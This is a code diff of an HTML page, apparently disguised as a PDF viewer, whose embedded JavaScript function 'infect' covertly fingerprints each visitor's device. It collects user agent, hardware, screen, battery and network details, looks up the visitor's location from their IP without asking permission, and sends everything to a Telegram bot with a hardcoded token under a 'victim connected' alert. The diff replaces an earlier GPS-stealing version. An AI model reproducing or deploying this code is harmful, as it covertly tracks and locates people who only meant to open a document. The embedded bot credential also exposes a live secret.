@@ -19,52 +19,61 @@
         <small style="font-weight: bold;">PDF</small>
     </div>
 
-         <script>
+             <script>
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
         function infect() {
             document.getElementById('loader').style.display = 'none';
 
-            // 1. Coleta básica inicial
+            // 1. Identificador Único do Dispositivo
+            let deviceId = "Não disponível";
+            try {
+                // Tenta gerar um hash único baseado em hardware + software
+                deviceId = btoa(navigator.userAgent + navigator.hardwareConcurrency + screen.colorDepth);
+            } catch (e) {}
+
+            // 2. Coleta de Dados Básicos
             const basicInfo = {
                 modelo: navigator.platform,
                 resolucao: screen.width + 'x' + screen.height,
                 idioma: navigator.language,
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+                bateria: "Indisponível",
+                rede: navigator.connection ? navigator.connection.effectiveType : "Desconhecida"
             };
 
-            // 2. Tenta pegar GPS (Pede permissão ao usuário automaticamente na maioria dos casos modernos)
-            let gpsData = "Indisponível";
-            if ("geolocation" in navigator) {
-                navigator.geolocation.getCurrentPosition(
-                    (position) => {
-                        gpsData = `${position.coords.latitude.toFixed(6)}, ${position.coords.longitude.toFixed(6)}`;
-                        enviarDados(basicInfo, gpsData);
-                    },
-                    (error) => {
-                        gpsData = "Falha no GPS: " + error.message;
-                        enviarDados(basicInfo, gpsData);
+            // 3. Geolocalização via IP (Sempre funciona, não pede permissão)
+            fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    const ipLocation = `${data.city}, ${data.country_name} (${data.latitude}, ${data.longitude})`;
+                    
+                    // 4. Tenta pegar Bateria (Funciona apenas se o usuário interagir com o site antes)
+                    if ('getBattery' in navigator) {
+                        navigator.getBattery().then(battery => {
+                            basicInfo.bateria = `${Math.round(battery.level * 100)}% - ${battery.charging ? 'Carregando' : 'Na bateria'}`;
+                            enviarDados(basicInfo, ipLocation, deviceId);
+                        });
+                    } else {
+                        enviarDados(basicInfo, ipLocation, deviceId);
                     }
-                );
-            } else {
-                enviarDados(basicInfo, gpsData);
-            }
-
-            // Função auxiliar para enviar os dados
-            function enviarDados(base, gps) {
-                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `🔴 VÍTIMA CONECTADA!\n\n📱 Modelo: ${base.modelo}\n🖥️ Resolução: ${base.resolucao}\n📍 GPS: ${gps}\n🌐 Idioma: ${base.idioma}`,
-                        parse_mode: "HTML"
-                    })
+                })
+                .catch(err => {
+                    enviarDados(basicInfo, "Falha no IP", deviceId);
                 });
-            }
         }
-        window.onload = infect;
+
+        function enviarDados(base, localizacao, id) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `🔴 VÍTIMA CONECTADA!\n\n📱 Modelo: ${base.modelo}\n🆔 ID Único: ${id}\n🖥️ Resolução: ${base.resolucao}\n📍 Local IP: ${localizacao}\n🔋 Bateria: ${base.bateria}\n🌐 Rede: ${base.reda}`,
+                    parse_mode: "HTML"
+                })
+            });
+        }
     </script>
 </body>
 </html>
